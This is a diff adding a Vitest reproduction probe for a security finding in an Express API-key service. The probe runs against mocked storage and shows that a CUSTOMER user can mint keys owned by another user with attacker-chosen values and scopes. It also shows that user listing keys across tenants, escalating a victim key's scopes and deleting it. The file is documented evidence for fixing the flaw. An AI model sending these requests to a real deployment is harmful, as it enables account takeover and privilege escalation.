@@ -1,0 +1,160 @@
+// D-27 REPRODUCTION PROBE — evidence only, NOT a security regression test.
+// It asserts the CURRENT vulnerable behaviour so the reproduction is concrete.
+// A passing run here means the vulnerability reproduces; it is not a pass for security.
+// Synthetic keys and an in-memory store only. No database, no network.
+// Prints status codes and booleans; never prints raw keys or hashes.
+
+import express from 'express';
+import type { Server } from 'node:http';
+import { createHash, randomBytes } from 'node:crypto';
+import { afterAll, beforeAll, describe, expect, it, vi } from 'vitest';
+
+const store = vi.hoisted(() => ({
+  role: 'CUSTOMER',
+  nextId: 100,
+  keys: [] as Array<Record<string, any>>,
+}));
+
+vi.mock('@prisma/client', () => ({ PrismaClient: class {}, Prisma: {} }));
+vi.mock('../src/config/prismaAdapter.js', () => ({ prismaClientOptions: () => ({}) }));
+vi.mock('../src/services/auth.service.js', () => ({ authIdentityContext: () => ({}) }));
+
+vi.mock('../src/config/database.js', async (importOriginal) => {
+  const actual = await importOriginal<typeof import('../src/config/database.js')>();
+  const fakeDb = {
+    user: {
+      findUnique: async ({ where }: { where: { id: number } }) => ({
+        id: where.id, account_status: 'ACTIVE', tenant_id: 2, role_id: 3, role: { name: store.role },
+      }),
+    },
+    apiKey: {
+      create: async ({ data }: { data: Record<string, any> }) => {
+        const row = { id: store.nextId++, tenant_id: null, environment: 'SANDBOX', is_active: true, scopes: [], rate_limit_per_min: null, quota_per_day: null, rotated_at: null, last_used_at: null, created_at: new Date(), updated_at: new Date(), name: '', key_prefix: '', ...data };
+        store.keys.push(row);
+        return row;
+      },
+      findMany: async ({ where = {} }: { where?: Record<string, any> } = {}) =>
+        store.keys.filter((k) => (where.user_id === undefined || k.user_id === where.user_id) && (where.is_active === undefined || k.is_active === where.is_active)),
+      findUnique: async ({ where }: { where: Record<string, any> }) =>
+        store.keys.find((k) => (where.id !== undefined && k.id === where.id) || (where.key_hash !== undefined && k.key_hash === where.key_hash)) ?? null,
+      findFirst: async ({ where }: { where: Record<string, any> }) =>
+        store.keys.find((k) =>
+          (where.key_hash === undefined || k.key_hash === where.key_hash) &&
+          (where.is_active === undefined || k.is_active === where.is_active) &&
+          (where.scopes === undefined || k.scopes.includes(where.scopes.has))) ?? null,
+      update: async ({ where, data }: { where: { id: number }; data: Record<string, any> }) => {
+        const row = store.keys.find((k) => k.id === where.id);
+        if (!row) throw new Error('not found');
+        Object.assign(row, data);
+        return row;
+      },
+      delete: async ({ where }: { where: { id: number } }) => {
+        const idx = store.keys.findIndex((k) => k.id === where.id);
+        const [row] = store.keys.splice(idx, 1);
+        return row;
+      },
+    },
+    auditLog: { create: async () => ({}) },
+  };
+  return {
+    ...actual,
+    withTenantContext: async (_context: unknown, run: (db: unknown) => unknown) => run(fakeDb),
+  };
+});
+
+import { apiKeyRoutes } from '../src/routes/apiKey.routes.js';
+import { globalErrorHandler } from '../src/middleware/errorHandler.js';
+import { signAccessToken } from '../src/utils/token.js';
+import { resolveResellerKey } from '../src/services/smmPanel.service.js';
+import { verifyApiKey } from '../src/services/developerPlatform.service.js';
+
+const sha256 = (s: string) => createHash('sha256').update(s).digest('hex');
+const ATTACKER = 5;   // self-registered CUSTOMER, tenant 2
+const VICTIM = 9;     // another user, tenant 2
+let server: Server;
+let base: string;
+
+async function call(method: string, path: string, body?: unknown, userId = ATTACKER) {
+  const token = signAccessToken({ userId, email: 'probe@example.test', roleId: 3, roleName: 'CUSTOMER' });
+  const response = await fetch(`${base}${path}`, {
+    method,
+    headers: { authorization: `Bearer ${token}`, ...(body !== undefined ? { 'content-type': 'application/json' } : {}) },
+    ...(body !== undefined ? { body: JSON.stringify(body) } : {}),
+  });
+  const text = await response.text();
+  return { status: response.status, text, json: text ? JSON.parse(text) : null };
+}
+
+beforeAll(async () => {
+  const app = express();
+  app.use(express.json());
+  app.use('/api-keys', apiKeyRoutes);
+  app.use(globalErrorHandler);
+  server = app.listen(0, '127.0.0.1');
+  await new Promise<void>((resolve) => server.once('listening', resolve));
+  base = `http://127.0.0.1:${(server.address() as { port: number }).port}`;
+  // Victim's own legitimate key, seeded directly (no hash is printed anywhere).
+  store.keys.push({ id: 50, user_id: VICTIM, tenant_id: 2, name: 'victim integration', key_hash: sha256('victim-seed-not-a-credential'), key_prefix: 'vict1234', scopes: ['developers:read'], is_active: true, environment: 'SANDBOX', created_at: new Date(), updated_at: new Date() });
+  // A key in another tenant, to test cross-tenant metadata visibility.
+  store.keys.push({ id: 60, user_id: 77, tenant_id: 3, name: 'other tenant', key_hash: sha256('other-seed-not-a-credential'), key_prefix: 'othr5678', scopes: ['developers:read'], is_active: true, environment: 'SANDBOX', created_at: new Date(), updated_at: new Date() });
+});
+
+afterAll(async () => {
+  if (server) await new Promise<void>((resolve, reject) => server.close((e) => (e ? reject(e) : resolve())));
+});
+
+describe('D-27 reproduction: credential minting through POST /api-keys', () => {
+  it('a CUSTOMER can create a key owned by another user, with a key whose raw value the attacker chose, and scopes of their choice', async () => {
+    const raw = `wmpc_smm_${randomBytes(24).toString('hex')}`; // synthetic, attacker-chosen
+    const created = await call('POST', '/api-keys', {
+      userId: VICTIM,
+      name: 'probe',
+      keyHash: sha256(raw),
+      keyPrefix: raw.slice(0, 8),
+      scopes: ['smm:reseller'],
+    });
+    console.log(JSON.stringify({ step: 'POST /api-keys as CUSTOMER for victim user', status: created.status, victimOwnedRow: created.json?.data?.user_id === VICTIM, keyHashReturned: 'key_hash' in (created.json?.data ?? {}) }));
+    expect(created.status).toBe(201);
+    expect(created.json.data.user_id).toBe(VICTIM);
+
+    // Consumer 1: SMM reseller API resolves the raw key to the owner's user id.
+    const reseller = await resolveResellerKey(raw);
+    console.log(JSON.stringify({ step: 'resolveResellerKey(attacker-chosen key)', resolvedUserIsVictim: reseller.userId === VICTIM }));
+    expect(reseller.userId).toBe(VICTIM);
+
+    // Consumer 2: developer API verification (requires the wmck_ prefix).
+    const rawDev = `wmck_${randomBytes(24).toString('hex')}`;
+    const createdDev = await call('POST', '/api-keys', { userId: VICTIM, name: 'probe-dev', keyHash: sha256(rawDev), keyPrefix: rawDev.slice(0, 8), scopes: ['gift_cards:write'] });
+    const verified = await verifyApiKey(rawDev);
+    console.log(JSON.stringify({ step: 'verifyApiKey(attacker-chosen wmck_ key)', createStatus: createdDev.status, verifiedUserIsVictim: verified?.user_id === VICTIM, verifiedScopes: verified?.scopes ?? null, environment: verified?.environment ?? null }));
+    expect(verified?.user_id).toBe(VICTIM);
+  });
+
+  it('a CUSTOMER can list other users\' keys, including across tenants', async () => {
+    const list = await call('GET', '/api-keys');
+    const ids = (list.json?.data ?? []).map((k: { id: number }) => k.id);
+    console.log(JSON.stringify({ step: 'GET /api-keys as CUSTOMER (no filter)', status: list.status, rowCount: ids.length, containsVictimKey: ids.includes(50), containsOtherTenantKey: ids.includes(60) }));
+    expect(ids).toContain(50);
+    expect(ids).toContain(60);
+  });
+
+  it('a CUSTOMER can read a key by id and by prefix, and the rows carry no key_hash', async () => {
+    const byId = await call('GET', '/api-keys/50');
+    const byPrefix = await call('GET', '/api-keys/prefix/othr5678');
+    console.log(JSON.stringify({ step: 'GET /api-keys/50 and /prefix/... as CUSTOMER', byIdStatus: byId.status, byPrefixStatus: byPrefix.status, keyHashExposed: /key_hash/.test(byId.text) }));
+    expect(byId.status).toBe(200);
+    expect(byPrefix.status).toBe(200);
+  });
+
+  it('a CUSTOMER can change the scopes of, and deactivate or delete, another user\'s key in the same tenant', async () => {
+    const patched = await call('PATCH', '/api-keys/50', { scopes: ['developers:read', 'gift_cards:write', 'smm:reseller'] });
+    const row = store.keys.find((k) => k.id === 50);
+    console.log(JSON.stringify({ step: 'PATCH /api-keys/50 as CUSTOMER (victim key)', status: patched.status, scopesNowIncludeReseller: row?.scopes.includes('smm:reseller') }));
+    expect(patched.status).toBe(200);
+    expect(row?.scopes).toContain('smm:reseller');
+
+    const removed = await call('DELETE', '/api-keys/50');
+    console.log(JSON.stringify({ step: 'DELETE /api-keys/50 as CUSTOMER (victim key)', status: removed.status }));
+    expect(removed.status).toBe(200);
+  });
+});
